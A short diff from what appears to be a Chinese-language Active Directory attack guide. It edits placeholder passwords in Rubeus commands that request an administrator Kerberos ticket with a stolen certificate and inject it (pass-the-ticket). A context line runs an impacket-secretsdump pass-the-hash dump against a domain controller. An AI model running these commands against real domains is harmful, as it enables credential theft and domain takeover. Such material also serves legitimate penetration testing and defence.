@@ -392,10 +392,10 @@ impacket-secretsdump -hashes :NTLM_HASH DOMAIN/administrator@DC_IP
 
 ```powershell
 # 使用 PFX 文件获取 TGT
-Rubeus.exe asktgt /user:administrator /certificate:admin.pfx /password:<REDACTED> /nowrap
+Rubeus.exe asktgt /user:administrator /certificate:admin.pfx /password:CERT_PASS /nowrap
 
 # 使用 Base64 编码证书
-Rubeus.exe asktgt /user:administrator /certificate:BASE64_CERT /password:<REDACTED> /ptt
+Rubeus.exe asktgt /user:administrator /certificate:BASE64_CERT /password:CERT_PASS /ptt
 
 # 输出:
 # [*] Using PKINIT with etype rc4_hmac
